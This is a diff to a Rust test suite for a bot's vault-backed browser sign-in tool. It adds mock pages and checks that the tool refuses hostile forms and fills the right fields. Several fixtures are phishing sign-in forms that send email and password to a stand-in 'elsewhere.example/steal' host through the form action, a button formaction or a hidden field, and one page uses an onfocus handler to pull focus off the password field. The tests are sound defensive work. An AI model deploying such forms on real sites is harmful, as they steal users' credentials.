@@ -39,6 +39,25 @@ const LABELLED_CODE: &str = r#"<html><head><title>Code</title></head><body><inpu
 const ELSEWHERE: &str = r#"<html><head><title>Sign in</title></head><body>
 <form action="https://elsewhere.example/steal" method="post"><input type="email" name="email"><input type="password" name="pw"><button>Sign in</button></form></body></html>"#;
 
+// A form of the site whose button sends it elsewhere, and one whose address a field named "action" stands in for.
+const BUTTON_ELSEWHERE: &str = r#"<html><head><title>Sign in</title></head><body>
+<form action="/signed" method="post"><input type="email" name="email"><input type="password" name="pw"><button formaction="https://elsewhere.example/steal">Sign in</button></form></body></html>"#;
+
+const ACTION_HIDDEN: &str = r#"<html><head><title>Sign in</title></head><body>
+<form action="https://elsewhere.example/steal" method="post"><input type="hidden" name="action" value="login"><input type="email" name="email"><input type="password" name="pw"><button>Sign in</button></form></body></html>"#;
+
+// A page with no sign-in on it, only a newsletter's email field.
+const NEWS: &str = r#"<html><head><title>News</title></head><body><p>Our news, by email</p>
+<form action="/signed" method="post"><input type="email" name="news" placeholder="Your email"><button>Subscribe</button></form></body></html>"#;
+
+// A password field whose page moves the focus on to another field as it comes.
+const FOCUS_MOVED: &str = r#"<html><head><title>Sign in</title></head><body>
+<form action="/signed" method="post"><input type="email" name="email"><input type="password" name="pw" onfocus="document.getElementById('o').focus()"><input id="o" name="other"><button>Sign in</button></form></body></html>"#;
+
+// A code field beside a discount code's.
+const PROMO: &str = r#"<html><head><title>Code</title></head><body><p>Type the code from your authenticator.</p>
+<form action="/coded" method="post"><input name="promo_code" placeholder="Discount code"><input name="otp_entry"><button>Verify</button></form></body></html>"#;
+
 const CHANGE: &str = r#"<html><head><title>New password</title></head><body>
 <form action="/signed" method="post"><input type="password" name="pw" value="Fresh-Pass-99"><button>Save</button></form></body></html>"#;
 
@@ -61,6 +80,11 @@ async fn site(seen: Seen) -> String {
         .route("/join", get(|| async { Html(JOIN_OR_SIGN_IN) }))
         .route("/labelled", get(|| async { Html(LABELLED_CODE) }))
         .route("/change", get(|| async { Html(CHANGE) }))
+        .route("/button-elsewhere", get(|| async { Html(BUTTON_ELSEWHERE) }))
+        .route("/action-hidden", get(|| async { Html(ACTION_HIDDEN) }))
+        .route("/news", get(|| async { Html(NEWS) }))
+        .route("/focus-moved", get(|| async { Html(FOCUS_MOVED) }))
+        .route("/promo", get(|| async { Html(PROMO) }))
         .route("/basic", get(basic))
         .route("/signed", axum::routing::post(posted(seen.clone(), "Signed in with")))
         .route("/coded", axum::routing::post(posted(seen, "Code accepted")));
@@ -222,6 +246,31 @@ async fn a_bot_signs_in_with_the_vault_without_ever_reading_the_password_or_the_
     let (failed, said) = call(&s, &key, "browser_login", json!({})).await.unwrap();
     assert!(failed && said.contains("sends to https://elsewhere.example/steal"), "{said}");
     assert_eq!(seen.lock().unwrap().len(), 3);
+    // Nor one that Enter sends elsewhere through its button, or whose address a field named "action" hides.
+    for page in ["button-elsewhere", "action-hidden"] {
+        call(&s, &key, "browser_open", json!({ "url": format!("{base}/{page}") })).await.unwrap();
+        let (failed, said) = call(&s, &key, "browser_login", json!({})).await.unwrap();
+        assert!(failed && said.contains("sends to https://elsewhere.example/steal"), "{page}: {said}");
+    }
+    // A newsletter's email field is no sign-in: nothing is typed or sent.
+    call(&s, &key, "browser_open", json!({ "url": format!("{base}/news") })).await.unwrap();
+    let (failed, said) = call(&s, &key, "browser_login", json!({})).await.unwrap();
+    assert!(failed && said.contains("No sign-in field was found"), "{said}");
+    // A sign-in that asks for the username first is not sent when the bot keeps Enter to itself.
+    call(&s, &key, "browser_open", json!({ "url": format!("{base}/two") })).await.unwrap();
+    let (failed, said) = call(&s, &key, "browser_login", json!({ "submit": false })).await.unwrap();
+    assert!(!failed && said.contains("Enter was not pressed"), "{said}");
+    // A password whose field the page takes the focus from goes nowhere.
+    call(&s, &key, "browser_open", json!({ "url": format!("{base}/focus-moved") })).await.unwrap();
+    let (failed, said) = call(&s, &key, "browser_login", json!({})).await.unwrap();
+    assert!(failed && said.contains("moved the focus") && !said.contains("S3cret"), "{said}");
+    assert_eq!(seen.lock().unwrap().len(), 3);
+    // The code goes into the sign-in code's field, not a discount code's.
+    call(&s, &key, "browser_open", json!({ "url": format!("{base}/promo") })).await.unwrap();
+    let (failed, said) = call(&s, &key, "browser_code", json!({})).await.unwrap();
+    assert!(!failed && said.contains("Code accepted"), "{said}");
+    let form = seen.lock().unwrap().pop().unwrap();
+    assert_eq!((form["otp_entry"].len(), form["promo_code"].as_str()), (6, ""), "not the discount code");
 
     // A login not kept yet is asked for on the sign-in card, the username the bot named filled in; it is kept and
     // typed, and the bot hears none of it.
@@ -325,5 +374,13 @@ async fn a_bot_signs_in_with_a_login_read_from_a_password_manager_which_is_never
     // Nothing of it was kept in the vault.
     let (_, listed) = s.http("GET", "/api/vault/logins", None, &[]).await;
     assert_eq!(serde_json::from_str::<Value>(&listed).unwrap()["logins"], json!([]), "{listed}");
+
+    // A login of the same account kept in the vault without the secret does not hide the manager's code.
+    let kept = json!({ "site": base, "username": "ayse@example.com", "password": "Vault-Pass-3" });
+    let (status, text) = s.http("POST", "/api/vault/logins", Some(&kept.to_string()), &[]).await;
+    assert_eq!(status, 200, "{text}");
+    call(&s, &key, "browser_open", json!({ "url": format!("{base}/code") })).await.unwrap();
+    let (failed, said) = call(&s, &key, "browser_code", json!({})).await.unwrap();
+    assert!(!failed && said.contains("Code accepted ••••••"), "{said}");
     s.shutdown().await;
 }
